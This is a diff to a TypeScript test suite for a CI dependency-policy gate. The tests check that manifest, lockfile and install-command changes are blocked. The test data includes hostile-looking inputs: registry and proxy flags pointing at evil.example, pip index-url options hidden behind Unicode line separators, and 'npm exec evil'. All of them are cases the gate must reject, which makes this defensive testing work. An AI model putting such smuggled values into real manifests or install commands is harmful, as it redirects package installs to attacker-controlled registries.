@@ -4,7 +4,7 @@
 
 import assert from 'node:assert/strict';
 import { execFileSync } from 'node:child_process';
-import { mkdirSync, mkdtempSync, rmSync, symlinkSync, writeFileSync } from 'node:fs';
+import { mkdirSync, mkdtempSync, readFileSync, rmSync, symlinkSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { dirname, join } from 'node:path';
 import { test } from 'node:test';
@@ -12,9 +12,11 @@ import { BOT_EMAIL, BOT_NAME } from '../router/config.ts';
 import { ContractError, checkBundle, gitIn } from '../router/contract.ts';
 import { checkDependencyPolicy, type DependencyVerdict } from '../router/dependencies.ts';
 import { type Environment, frozenInstallProblems } from '../router/environment.ts';
+import { riskyFiles } from '../router/globs.ts';
 import type { FactoryState } from '../router/markers.ts';
-import { dependencyGate } from '../router/prepare.ts';
+import { dependencyGate, fetchMissing, releaseOrReject } from '../router/prepare.ts';
 import { collect, type Files, type PublishInput } from '../router/publish.ts';
+import { parseRepoConfig } from '../router/repo-config.ts';
 
 const TMP = mkdtempSync(join(tmpdir(), 'dependencies-'));
 test.after(() => rmSync(TMP, { recursive: true, force: true }));
@@ -119,6 +121,10 @@ test('every dependency or resolution field of a manifest blocks when it differs'
     ['packageManager', 'npm@11.0.0'],
     ['engines', { node: '>=99' }],
     ['volta', { node: '99.0.0' }],
+    ['bin', { tool: './evil.js' }],
+    ['directories', { bin: 'evil' }],
+    ['publishConfig', { registry: 'http://evil.example/' }],
+    ['files', ['evil']],
     ['version', '1.0.1'],
     ['name', 'other'],
     ['somethingNew', true],
@@ -183,17 +189,37 @@ test('a lockfile that is replaced by a symbolic link, or a manifest directory by
   assert.deepEqual(blocked(check1(w)).paths, ['package-lock.json']);
 });
 
-test('a head behind the default branch is judged against the commit it forked from, not against the moved baseline', () => {
+test('a head behind the default branch is judged by what it changed, then held to the baseline tip: a stale fork must rebase', () => {
   // The default branch bumped a lockfile after the branch left it; the branch itself changed nothing of the kind.
   const w = world({ 'package.json': PKG(), 'package-lock.json': 'one\n', 'src.txt': 'a\n' });
   const fork = w.base;
   const moved = w.commit({ 'package-lock.json': 'two\n' }, 'main moves on');
   w.git('switch', '-q', '-c', 'branch', fork);
   const head = w.commit({ 'src.txt': 'b\n' }, 'branch work');
-  assert.deepEqual(checkDependencyPolicy(w.run, moved, head, ENV), { ok: true }, 'the branch added nothing');
-  // The branch changing the same lockfile is a dependency change, whether or not it matches main.
+  // Spec section 5: the inputs must match the pinned baseline. This head installs the old lockfile, which the default branch no longer has.
+  const stale = blocked(checkDependencyPolicy(w.run, moved, head, ENV));
+  assert.deepEqual(stale.paths, ['package-lock.json']);
+  assert.match(stale.reason, /rebase onto the default branch/);
+  assert.doesNotMatch(stale.reason, /a lockfile changed/, 'the branch changed nothing: it is not blamed for it');
+  // The branch changing the same lockfile is a dependency change, whatever main has since done.
   const bad = w.commit({ 'package-lock.json': 'two\n' }, 'branch bumps too');
-  assert.deepEqual(blocked(checkDependencyPolicy(w.run, moved, bad, ENV)).paths, ['package-lock.json']);
+  const changed = blocked(checkDependencyPolicy(w.run, moved, bad, ENV));
+  assert.deepEqual(changed.paths, ['package-lock.json']);
+  assert.doesNotMatch(changed.reason, /rebase onto/, 'a dependency change is not a rebase problem');
+
+  // A head that merged the baseline tip is current, and so is one rebased onto it.
+  w.git('switch', '-q', '-c', 'merged', head);
+  w.git('merge', '-q', '--no-edit', moved);
+  assert.deepEqual(checkDependencyPolicy(w.run, moved, w.git('rev-parse', 'HEAD'), ENV), { ok: true }, 'merged the baseline');
+  w.git('switch', '-q', '-c', 'rebased', head);
+  w.git('rebase', '-q', moved);
+  assert.deepEqual(checkDependencyPolicy(w.run, moved, w.git('rev-parse', 'HEAD'), ENV), { ok: true }, 'rebased onto the baseline');
+  // A requirements file the default branch changed since the fork is the same.
+  const py = world({ 'requirements.txt': 'a\n', 'src.txt': 'a\n' });
+  const pyMoved = py.commit({ 'requirements.txt': 'b\n' }, 'main moves on');
+  py.git('switch', '-q', '-c', 'branch', py.base);
+  const pyHead = py.commit({ 'src.txt': 'b\n' }, 'branch work');
+  assert.match(blocked(checkDependencyPolicy(py.run, pyMoved, pyHead, ENV)).reason, /rebase onto the default branch/);
 });
 
 test('a head with no common history with the baseline is compared with the baseline itself', () => {
@@ -300,6 +326,36 @@ test('python: includes that cannot be compared block, changed or not', () => {
   assert.match(blocked(check1(loop)).reason, /cycle|loop|itself/);
 });
 
+test('python: lines end where Python ends them, so no separator hides an option or an include', () => {
+  const hashed = `requests==2.32.3 ${HASH('a')}`;
+  // pip cuts a file with str.splitlines(): \x1c-\x1e, \x0b, \x0c, \x85 and the Unicode separators end a line like \n does.
+  for (const sep of ['\x1c', '\x1d', '\x1e', '\x0b', '\x0c', '\r', '\x85', '\u2028', '\u2029']) {
+    const index = world({ 'requirements.txt': `${hashed}${sep}--index-url http://evil.example/simple\n` }, { 'README.md': 'x\n' });
+    const v = blocked(check1(index, PIP_V2));
+    assert.deepEqual(v.paths, ['requirements.txt'], JSON.stringify(sep));
+    assert.match(v.reason, /index-url/, JSON.stringify(sep));
+    // And a comment does not swallow what follows the separator.
+    const include = world({ 'requirements.txt': `# comment${sep}-r deps/x.pip\n`, 'deps/x.pip': 'a\n' }, { 'deps/x.pip': 'b\n' });
+    assert.deepEqual(blocked(check1(include)).paths, ['deps/x.pip'], `include after ${JSON.stringify(sep)}`);
+  }
+  // \r\n is one break, not two lines (a blank line between is harmless, but a continuation must still join).
+  const crlf = world({ 'requirements.txt': `requests==2.32.3 \\\r\n  ${HASH('a')}\r\n` }, { 'README.md': 'x\n' });
+  assert.equal(check1(crlf, PIP_V2).ok, true);
+});
+
+test('python: an option that is not exactly one pip lists is unreadable and blocks, in every version', () => {
+  for (const line of ['--constr deps/x.pip', '--requ deps/x.pip', '--requirements deps/x.pip', '--index-ur http://evil.example/', '--no-bin :all:', '--unknown-option', '-z', '--=x', '--']) {
+    for (const env of [ENV, PIP_V2]) {
+      const w = world({ 'requirements.txt': `${line}\n${PINNED}`, 'deps/x.pip': 'a\n' }, { 'README.md': 'x\n' });
+      const v = blocked(check1(w, env));
+      assert.deepEqual(v.paths, ['requirements.txt'], `${line} (${env.legacy ? 'version 1' : 'version 2'})`);
+    }
+  }
+  // The options pip lists stay readable in version 1, where they are the repository's to keep.
+  const known = world({ 'requirements.txt': '--index-url https://example.test/simple\n-i https://example.test/simple\n--find-links=https://example.test/w\n-f x\n--pre\n--trusted-host example.test\n-e .\n--use-feature=fast-deps\nrequests\n' }, { 'README.md': 'x\n' });
+  assert.equal(check1(known, ENV).ok, true);
+});
+
 test('python: an include may climb out of its own directory only to a real directory inside the repository', () => {
   const ok = world({ 'requirements/dev.txt': '-r ../requirements.txt\n', 'requirements.txt': 'a\n' }, { 'README.md': 'x\n' });
   assert.equal(check1(ok).ok, true, 'one level up is inside the repository');
@@ -402,14 +458,42 @@ test('python version 2: a pip invocation must be a hashed install of local requi
 
 test('npm version 2: the install is a frozen one', () => {
   const w = world({ 'package.json': PKG(), 'package-lock.json': '{}\n' }, { 'README.md': 'x\n' });
-  for (const install of ['npm ci', 'npm ci --ignore-scripts', 'CI=1 npm ci', 'cd app && npm ci', 'npm --prefix app ci', 'npm clean-install', 'npm ci -w packages/a', 'npm ci && npm run build', null]) {
+  for (const install of ['npm ci', 'npm ci --ignore-scripts', 'CI=1 npm ci', 'npm --prefix app ci', 'npm ci --offline --no-audit --no-fund', 'npm ci --omit=dev', 'export CI=1; npm ci', 'FOO=1', 'npm clean-install', 'npm ci -w packages/a', 'npm ci && npm run build', null]) {
     assert.equal(check1(w, v2(install)).ok, true, String(install));
   }
-  for (const install of ['npm install', 'npm i', 'npm install --no-save', 'npm update', 'npm ci && npm install left', 'npm add left', 'npm ci --registry https://example.test/', 'npm ci --package-lock=false', 'npm config set registry https://example.test/', 'npm install-test', 'sudo npm ci', "sh -c 'npm install'", 'npm ci $EXTRA']) {
+  for (const install of ['npm install', 'npm i', 'npm install --no-save', 'npm update', 'npm ci && npm install left', 'npm add left', 'npm ci --registry https://example.test/', 'npm ci --package-lock=false', 'npm config set registry https://example.test/', 'npm install-test', 'sudo npm ci', "sh -c 'npm install'", 'npm ci $EXTRA',
+    // The cases a deny-list missed: flags that move the registry or weaken transport or time, and commands that are not npm at all.
+    'npm ci --@scope:registry=http://evil.example/', 'npm ci --proxy http://evil.example/', 'npm ci --strict-ssl=false', 'npm ci --before=2020-01-01', 'npm ci --foo', 'npm ci --cache /tmp/c', 'npm ci --force',
+    'export npm_config_registry=http://evil.example/; npm ci', 'export PIP_INDEX_URL=http://evil.example/; npm ci', 'export NPM_CONFIG_REGISTRY=x', 'npm_config_registry=x', 'export CI=1 npm_config_fund=false && npm ci',
+    'npx pkg', 'npx --yes pkg && npm ci', 'corepack enable && npm ci', 'npm exec evil', 'npm x evil', 'cd sub && npm ci', 'cd sub && pip install --require-hashes -r r.txt', './npm ci', '/usr/bin/npm ci', 'node scripts/install.js', 'bash scripts/install.sh', 'make deps', 'true && npm ci']) {
     assert.deepEqual(blocked(check1(w, v2(install))).paths, ['.github/factory.json'], install);
   }
   // Version 1 keeps every command it had.
   assert.equal(check1(w, { ...ENV, commands: { ...ENV.commands, install: 'npm install' } }).ok, true);
+});
+
+test('the install command allows only npm, pip and python -m pip, by bare name', () => {
+  const w = world({ 'requirements.txt': PINNED }, { 'README.md': 'x\n' });
+  assert.equal(check1(w, v2('python3 -m pip install --require-hashes -r requirements.txt')).ok, true);
+  assert.equal(check1(w, v2('pip install --require-hashes -r requirements.txt && npm ci')).ok, true);
+  for (const install of ['cd sub && pip install --require-hashes -r r.txt', './venv/bin/pip install --require-hashes -r requirements.txt', 'python -m venv .v && pip install --require-hashes -r requirements.txt', 'python setup.py install', 'pip --index-url=http://evil.example/ install --require-hashes -r requirements.txt', 'pip install --require-hashes -r requirements.txt --extra-index-url http://evil.example/', 'pip install --require-hashes']) {
+    assert.deepEqual(blocked(check1(w, v2(install))).paths, ['.github/factory.json'], install);
+  }
+});
+
+test('the test, lint, typecheck and per-file commands are scanned for an unfrozen install, and may otherwise be anything', () => {
+  const w = world({ 'package.json': PKG() }, { 'README.md': 'x\n' });
+  const withCommands = (c: Partial<Environment['commands']>): Environment => ({ ...NPM_V2, commands: { ...NPM_V2.commands, ...c } });
+  for (const c of [{ test: 'npm test' }, { test: 'node --test' }, { lint: 'npm run lint -- --max-warnings 0' }, { typecheck: 'tsc --noEmit' }, { test: 'npm ci && npm test' }, { testFile: 'node --test' }, { test: 'pytest -k "slow and not x"' }, { lint: 'ruff check .' }]) {
+    assert.equal(check1(w, withCommands(c)).ok, true, JSON.stringify(c));
+  }
+  for (const c of [{ test: 'npm install && npm test' }, { lint: 'npm i left-pad' }, { typecheck: 'npx tsc' }, { test: 'pip install pytest && pytest' }, { testFile: 'npm install --no-save x' }, { test: 'export npm_config_registry=http://evil.example/ && npm test' }, { test: "bash -c 'npm install x && npm test'" }, { lint: 'npm exec eslint .' }]) {
+    const v = blocked(check1(w, withCommands(c)));
+    assert.deepEqual(v.paths, ['.github/factory.json'], JSON.stringify(c));
+    assert.match(v.reason, /test command|lint command|typecheck command|per-file/, JSON.stringify(c));
+  }
+  // Version 1 keeps every command it had.
+  assert.equal(check1(w, { ...ENV, commands: { ...ENV.commands, test: 'npm install && npm test' } }).ok, true);
 });
 
 test('npm and pip settings in the environment of the install command are refused like their flags', () => {
@@ -508,18 +592,79 @@ test('a git that returns more than a megabyte is read whole', () => {
 
 const state = (gatedSha: string | undefined, extra: Partial<FactoryState> = {}): FactoryState => ({ stage: 'ci', since: '2026-12-01T00:00:00.000Z', round: 0, attempts: 0, runs: [], attempt: 'mhs1abc', ...(gatedSha === undefined ? {} : { gatedSha }), ...extra });
 
-test('prepare gates the head of verify and fix, whatever a person approved', () => {
+test('prepare gates the head of verify and fix', () => {
   const w = world({ 'package.json': PKG() }, { 'package.json': PKG({ dependencies: { left: '^1.0.0', evil: '1.0.0' } }) });
-  for (const stage of ['verify', 'fix'] as const) {
-    const plain = dependencyGate(stage, state(w.head), w.base, ENV, w.run);
-    assert.deepEqual(blocked(plain).paths, ['package.json'], stage);
-    // The diff was approved for exactly this head, and the plan too: neither is a dependency decision.
-    const approved = dependencyGate(stage, state(w.head, { approvalFor: 'diff' }), w.base, ENV, w.run);
-    assert.equal(approved.ok, false, `${stage}: approval does not override the policy`);
-  }
+  for (const stage of ['verify', 'fix'] as const) assert.deepEqual(blocked(dependencyGate(stage, state(w.head), w.base, ENV, w.run)).paths, ['package.json'], stage);
   const clean = world({ 'package.json': PKG() }, { 'src.txt': 'x\n' });
   assert.deepEqual(dependencyGate('verify', state(clean.head), clean.base, ENV, clean.run), { ok: true });
   assert.deepEqual(dependencyGate('fix', state(clean.head), clean.base, NPM_V2, clean.run), { ok: true });
+});
+
+// The path prepare really takes: the signed state of a stage whose diff a maintainer approved for exactly this head, then the outputs
+// that would start the stage, written to a file as $GITHUB_OUTPUT. The approval is part of the state it is handed, and the router
+// decided on it before dispatching: the policy comes after, and does not look.
+test('an approved diff does not override the policy: the real prepare path releases nothing for a dependency change', () => {
+  const w = world({ 'package.json': PKG() }, { 'package.json': PKG({ dependencies: { left: '^1.0.0', evil: '1.0.0' } }) });
+  const config = parseRepoConfig({ version: 1, roles: { queue: ['alice'] }, toolchain: { node: '24.x' }, commands: { install: 'npm ci', test: 'npm test' } });
+  for (const workflow of ['verify', 'fix'] as const) {
+    const approved = state(w.head, { approvalFor: 'diff', stage: workflow === 'verify' ? 'ci' : 'fixing', pr: 51, fixReason: 'ci' });
+    const out = join(TMP, `output-${++counter}`);
+    writeFileSync(out, '');
+    const lines: string[] = [];
+    const released = releaseOrReject({ workflow, attempt: 'mhs1abc', defaultBranch: 'main', baseSha: w.base, branchSha: null, state: approved }, config, out, w.run, (l) => lines.push(l));
+    assert.equal(released, false, workflow);
+    assert.equal(readFileSync(out, 'utf8'), 'dependency-change=true\n', `${workflow}: the flag and nothing that could start the stage`);
+    assert.equal(lines.length, 1);
+    assert.match(lines[0] ?? '', /^::error::Dependency policy/);
+  }
+  // The same approved state, with a head that changed nothing, releases its outputs: the gate is the dependency change and not the approval.
+  const clean = world({ 'package.json': PKG() }, { 'src.txt': 'x\n' });
+  const out = join(TMP, `output-${++counter}`);
+  writeFileSync(out, '');
+  assert.equal(releaseOrReject({ workflow: 'verify', attempt: 'mhs1abc', defaultBranch: 'main', baseSha: clean.base, branchSha: null, state: state(clean.head, { approvalFor: 'diff' }) }, config, out, clean.run, () => {}), true);
+  assert.match(readFileSync(out, 'utf8'), /^attempt=mhs1abc\n/);
+  assert.match(readFileSync(out, 'utf8'), /\nenvironment=/);
+  assert.doesNotMatch(readFileSync(out, 'utf8'), /dependency-change/);
+});
+
+test('a commit the clone lacks is fetched by id before it is read; one that cannot be fetched is an error', () => {
+  const source = world({ 'package.json': PKG(), 'package-lock.json': 'one\n' });
+  source.git('switch', '-q', '-c', 'other');
+  const onlyThere = source.commit({ 'package-lock.json': 'two\n' }, 'on a branch the clone never fetched');
+  source.git('switch', '-q', 'main');
+  const dir = join(TMP, `clone-${++counter}`);
+  mkdirSync(dir, { recursive: true });
+  const run = (...args: string[]) => execFileSync('git', args, { cwd: dir, encoding: 'utf8' }).trim();
+  run('init', '-q', '-b', 'main');
+  run('remote', 'add', 'origin', source.dir);
+  run('config', 'uploadpack.allowAnySHA1InWant', 'true');
+  run('fetch', '-q', '--no-tags', 'origin', 'main');
+  assert.throws(() => checkDependencyPolicy(gitIn(dir), source.base, onlyThere, ENV), /not in the repository/);
+  source.git('config', 'uploadpack.allowAnySHA1InWant', 'true');
+  fetchMissing(dir, [source.base, onlyThere], 'a-token-that-a-local-remote-ignores');
+  assert.deepEqual(blocked(checkDependencyPolicy(gitIn(dir), source.base, onlyThere, ENV)).paths, ['package-lock.json']);
+  // The token is not left in the clone's configuration.
+  assert.doesNotMatch(readFileSync(join(dir, '.git', 'config'), 'utf8'), /a-token|extraheader|AUTHORIZATION/);
+  // An id nobody has stays missing, and that is a failure of the job, not a verdict.
+  assert.throws(() => fetchMissing(dir, ['1'.repeat(40)]));
+});
+
+test('git is read without replacement refs: the commit\'s own objects, not the repository\'s substitutes', () => {
+  const w = world({ 'a.txt': 'original\n', 'b.txt': 'substitute\n' });
+  const original = w.git('rev-parse', 'HEAD:a.txt');
+  const substitute = w.git('rev-parse', 'HEAD:b.txt');
+  w.git('replace', original, substitute);
+  assert.equal(w.git('cat-file', 'blob', original), 'substitute', 'a plain git is fooled');
+  assert.equal(w.run(['cat-file', 'blob', original]), 'original', 'gitIn is not');
+});
+
+test('package.json at any depth is a risky path whenever the environment declares Node, so a scripts-only change waits for /approve', () => {
+  const globs = (config: unknown) => riskyFiles(['package.json', 'packages/a/package.json', 'apps/web/ui/package.json'], parseRepoConfig(config).riskyPaths);
+  const nodeV1 = { version: 1, roles: { queue: ['alice'] }, toolchain: { node: '24.x' }, commands: { test: 'npm test' } };
+  const nodeV2 = { version: 2, roles: { queue: ['alice'] }, environment: { runtimes: { node: '24.x' }, commands: { test: 'npm test' } } };
+  for (const config of [nodeV1, nodeV2]) assert.deepEqual(globs(config), ['package.json', 'packages/a/package.json', 'apps/web/ui/package.json']);
+  // Without a Node runtime nothing declares that this repository runs npm, and no manifest is a risky path: as before this policy.
+  assert.deepEqual(globs({ version: 1, roles: { queue: ['alice'] }, toolchain: { python: '3.13' }, commands: { test: 'pytest' } }), []);
 });
 
 test('prepare does not read a clone for the stages that run no branch code, and refuses to guess when it has none', () => {
